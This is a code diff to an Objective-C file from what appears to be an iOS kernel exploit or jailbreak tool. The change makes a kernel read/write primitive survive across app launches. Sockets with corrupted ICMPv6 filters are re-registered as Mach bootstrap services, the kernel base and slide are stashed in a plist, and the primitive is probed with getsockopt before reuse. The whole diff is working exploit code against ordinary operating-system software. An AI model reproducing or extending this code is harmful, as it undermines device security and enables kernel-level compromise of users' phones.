@@ -6,10 +6,15 @@
 //
 
 #import <Foundation/Foundation.h>
+#import <dlfcn.h>
 #include <errno.h>
 #include <string.h>
 #include <sys/sysctl.h>
 #include <unistd.h>
+#include <time.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <netinet/icmp6.h>
 #include "fileport.h"
 #include "darksword.h"
 #include "offsets.h"
@@ -27,11 +32,25 @@ static bool transfer_krw_to_launchd_ios16(void);
 #define PERSIST_LOG(...) do { printf("(persist) " __VA_ARGS__); fflush(stdout); } while (0)
 
 // Names must stay stable across launches: the next process looks them up in the
-// same bootstrap namespace. Registering twice in one boot fails, which is fine
-// because a successful stash happens once per boot.
+// same bootstrap namespace. A stale registration from a decayed previous run is
+// replaced (unregister + re-register) so the stash always points at live sockets.
 #define PERSIST_SIMPLE_CONTROL_NAME "com.ffkrw.krw.control"
 #define PERSIST_SIMPLE_RW_NAME "com.ffkrw.krw.rw"
 #define PERSIST_SIMPLE_KEY @"KRWPrimitiveSimple"
+#define PERSIST_SIMPLE_FILE @"/var/mobile/Documents/ffkrw_krw_stash.plist"
+
+static NSDictionary *persist_simple_read_file(void)
+{
+    NSDictionary *dict = [NSDictionary dictionaryWithContentsOfFile:PERSIST_SIMPLE_FILE];
+    return [dict isKindOfClass:[NSDictionary class]] ? dict : nil;
+}
+
+static void persist_simple_write_file(NSDictionary *dict)
+{
+    if (!dict) return;
+    [dict writeToFile:PERSIST_SIMPLE_FILE atomically:YES];
+}
+
 
 // The app runs with com.apple.private.security.no-sandbox, so it can register a
 // service in its own bootstrap namespace and look it up from the next launch
@@ -89,7 +108,10 @@ static bool persist_check_rw(uint64_t base)
 
 NSString *persist_status_summary(void)
 {
-    NSDictionary *record = [[NSUserDefaults standardUserDefaults] dictionaryForKey:PERSIST_SIMPLE_KEY];
+    NSDictionary *record = persist_simple_read_file();
+    if (!record) {
+        record = [[NSUserDefaults standardUserDefaults] dictionaryForKey:PERSIST_SIMPLE_KEY];
+    }
     return [NSString stringWithFormat:@"record=%s stashed=%@ recovered=%@ service=%s base=0x%llx%@",
             record ? "yes" : "no",
             gPersistStashed ? @"yes" : @"no",
@@ -99,11 +121,66 @@ NSString *persist_status_summary(void)
             gPersistFailure.length ? [NSString stringWithFormat:@" failure=%@", gPersistFailure] : @""];
 }
 
+// bootstrap_unregister is not exported by iOS liblaunch, so resolve it at
+// runtime; when unavailable, a stale registration can only be kept or ignored.
+static kern_return_t persist_simple_unregister(mach_port_t bp, const char *name)
+{
+    static kern_return_t (*fn)(mach_port_t, const char *);
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        fn = (kern_return_t (*)(mach_port_t, const char *))dlsym(RTLD_DEFAULT, "bootstrap_unregister");
+        if (!fn) PERSIST_LOG("simple: bootstrap_unregister unavailable on this OS\n");
+    });
+    return fn ? fn(bp, name) : KERN_FAILURE;
+}
+
+static bool persist_simple_recover(void);
+
+static bool persist_simple_register(mach_port_t bp, const char *name, mach_port_t port)
+{
+    kern_return_t kr = bootstrap_register(bp, name, port);
+    if (kr == KERN_SUCCESS) {
+        PERSIST_LOG("simple: register %s kr=0x0 (ok)\n", name);
+        return true;
+    }
+    PERSIST_LOG("simple: register %s kr=0x%x (%s)\n", name, kr, mach_error_string(kr));
+    // Re-runs in the same boot produce fresh sockets; replace the stale
+    // registration so the stash always points at the live primitive.
+    kern_return_t ur = persist_simple_unregister(bp, name);
+    PERSIST_LOG("simple: unregister %s kr=0x%x (%s)\n", name, ur, mach_error_string(ur));
+    if (ur != KERN_SUCCESS) {
+        return false;
+    }
+    kr = bootstrap_register(bp, name, port);
+    PERSIST_LOG("simple: re-register %s kr=0x%x (%s)\n", name, kr, mach_error_string(kr));
+    return kr == KERN_SUCCESS;
+}
+
+static void persist_simple_forget(const char *reason)
+{
+    PERSIST_LOG("simple: forgetting stash (%s)\n", reason);
+    [[NSUserDefaults standardUserDefaults] removeObjectForKey:PERSIST_SIMPLE_KEY];
+    [[NSUserDefaults standardUserDefaults] synchronize];
+    [[NSFileManager defaultManager] removeItemAtPath:PERSIST_SIMPLE_FILE error:nil];
+    persist_simple_unregister(bootstrap_port, PERSIST_SIMPLE_CONTROL_NAME);
+    persist_simple_unregister(bootstrap_port, PERSIST_SIMPLE_RW_NAME);
+}
+
 static bool persist_simple_stash(void)
 {
+    if (gKRWPersistInfo.valid) {
+        control_socket = gKRWPersistInfo.control_socket;
+        rw_socket = gKRWPersistInfo.rw_socket;
+        kernel_base = gKRWPersistInfo.kernel_base;
+        kernel_slide = gKRWPersistInfo.kernel_slide;
+    }
     PERSIST_LOG("simple: stash begin control_fd=%d rw_fd=%d\n", control_socket, rw_socket);
     if (control_socket < 0 || rw_socket < 0) {
         gPersistFailure = @"no sockets";
+        return false;
+    }
+    if (kernel_base == 0) {
+        PERSIST_LOG("simple: stash refused, kernel base unknown\n");
         return false;
     }
 
@@ -125,32 +202,30 @@ static bool persist_simple_stash(void)
         return false;
     }
 
-    kern_return_t kr;
-
-    kr = bootstrap_register(bootstrap_port, PERSIST_SIMPLE_CONTROL_NAME, controlPort);
-    PERSIST_LOG("simple: bootstrap_register(control) kr=0x%x (%s)\n", kr, mach_error_string(kr));
-    if (kr != KERN_SUCCESS) {
-        gPersistFailure = @"register control";
-        return false;
-    }
-
-    kr = bootstrap_register(bootstrap_port, PERSIST_SIMPLE_RW_NAME, rwPort);
-    PERSIST_LOG("simple: bootstrap_register(rw) kr=0x%x (%s)\n", kr, mach_error_string(kr));
-    if (kr != KERN_SUCCESS) {
-        gPersistFailure = @"register rw";
-        return false;
+    bool controlRegistered = persist_simple_register(bootstrap_port, PERSIST_SIMPLE_CONTROL_NAME, controlPort);
+    bool rwRegistered = persist_simple_register(bootstrap_port, PERSIST_SIMPLE_RW_NAME, rwPort);
+    if (!controlRegistered || !rwRegistered) {
+        // Undo any half-registered new ports, then keep the old registration if
+        // it is still alive; otherwise future launches will just re-run.
+        if (controlRegistered) persist_simple_unregister(bootstrap_port, PERSIST_SIMPLE_CONTROL_NAME);
+        if (rwRegistered) persist_simple_unregister(bootstrap_port, PERSIST_SIMPLE_RW_NAME);
+        PERSIST_LOG("simple: register failed; checking existing registration\n");
+        gPersistFailure = @"register";
+        return persist_simple_recover();
     }
 
     NSDictionary *primitive = @{
         @"KernelBase" : @(kernel_base),
         @"KernelSlide" : @(kernel_slide),
         @"BootUUID" : persist_boot_uuid() ?: @"",
+        @"StashEpoch" : @((double)time(NULL)),
     };
     NSUserDefaults *defaults = [NSUserDefaults standardUserDefaults];
     [defaults setObject:primitive forKey:PERSIST_SIMPLE_KEY];
     [defaults synchronize];
     gPersistStashed = true;
     gPersistBase = kernel_base;
+    persist_simple_write_file(primitive);
     PERSIST_LOG("simple: stashed base=0x%llx slide=0x%llx boot=%s\n",
                 (unsigned long long)kernel_base, (unsigned long long)kernel_slide,
                 persist_boot_uuid().UTF8String ?: "?");
@@ -160,6 +235,9 @@ static bool persist_simple_stash(void)
 static bool persist_simple_recover(void)
 {
     NSDictionary *primitive = [[NSUserDefaults standardUserDefaults] dictionaryForKey:PERSIST_SIMPLE_KEY];
+    if (!primitive) {
+        primitive = persist_simple_read_file();
+    }
     if (!primitive) {
         PERSIST_LOG("simple: nothing stashed\n");
         return false;
@@ -197,7 +275,33 @@ static bool persist_simple_recover(void)
         if (controlFd >= 0) close(controlFd);
         if (rwFd >= 0) close(rwFd);
         gPersistFailure = @"makefd";
-        persist_drop_record();
+        persist_simple_forget("fileport_makefd failed");
+        return false;
+    }
+
+    double stashedEpoch = [primitive[@"StashEpoch"] doubleValue];
+    if (stashedEpoch > 0) {
+        PERSIST_LOG("simple: stash age %.1f min\n", (time(NULL) - stashedEpoch) / 60.0);
+    }
+
+    // Read-only probe through the corrupted control filter BEFORE any
+    // destructive SET: a decayed chain would otherwise write 32 bytes of
+    // garbage into whatever memory its stale pointer now targets.
+    uint8_t probe[0x20];
+    socklen_t probeLen = sizeof(probe);
+    int probeRes = getsockopt(controlFd, IPPROTO_ICMPV6, ICMP6_FILTER, probe, &probeLen);
+    int probeErrno = errno;
+    uint64_t probePtr = probeRes == 0 ? *(uint64_t *)probe : 0;
+    PERSIST_LOG("simple: probe getsockopt(control) res=%d errno=%d ptr=0x%llx\n",
+                probeRes, probeErrno, (unsigned long long)probePtr);
+    if (probeRes != 0) {
+        gPersistFailure = @"probe";
+        persist_simple_forget("probe getsockopt failed, chain decayed");
+        return false;
+    }
+    if (probePtr <= 0xffff000000000000ULL) {
+        gPersistFailure = @"probe stale";
+        persist_simple_forget("probe: stale filter target, chain decayed");
         return false;
     }
 
@@ -208,7 +312,7 @@ static bool persist_simple_recover(void)
         close(controlFd);
         close(rwFd);
         gPersistFailure = @"zero base";
-        persist_drop_record();
+        persist_simple_forget("stashed base is zero");
         return false;
     }
 
@@ -224,7 +328,7 @@ static bool persist_simple_recover(void)
         close(controlFd);
         close(rwFd);
         gPersistFailure = @"verify";
-        persist_drop_record();
+        persist_simple_forget("verify failed, stashed sockets decayed");
         return false;
     }
 
